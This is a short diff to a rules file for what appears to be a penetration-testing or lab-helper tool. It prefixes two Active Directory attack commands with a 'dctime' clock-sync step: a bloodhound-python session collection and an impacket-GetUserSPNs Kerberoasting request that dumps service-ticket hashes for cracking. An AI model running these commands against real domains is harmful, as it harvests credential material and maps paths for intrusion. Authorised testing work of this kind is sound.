@@ -103,7 +103,7 @@
   "id": "system-shell-no-sessions", "tier": "definite", "confidence": "med",
   "match": "box", "require": {"graph": true, "sessions": 0}, "where": {"proof": true, "group": true},
   "text": "You own {boxes.names} but the BloodHound import has no sessions - collect again as admin so logged-on users (and their paths) show up, then import the new zip; Paths merges it.",
-  "command": "bloodhound-python -u '<USER>' -p '<PASS>' -d '<DOMAIN>' -ns $DC_IP -c Session,LoggedOn,LocalAdmin --zip",
+  "command": "dctime $DC_IP bloodhound-python -u '<USER>' -p '<PASS>' -d '<DOMAIN>' -ns $DC_IP -c Session,LoggedOn,LocalAdmin --zip",
   "cardId": "v3-ad-1"
  },
  {
@@ -147,7 +147,7 @@
   "id": "kerberoast-available", "tier": "definite", "confidence": "med",
   "match": "graphFlagCount", "require": {"graph": true}, "where": {"flag": "hasspn", "withCred": true},
   "text": "{count} kerberoastable account(s) not cracked yet ({names}) - any domain cred can request their tickets.",
-  "command": "impacket-GetUserSPNs '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -outputfile kerberoast.txt",
+  "command": "dctime $DC_IP impacket-GetUserSPNs '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -outputfile kerberoast.txt",
   "cardId": "v3-ad-3"
  },
  {
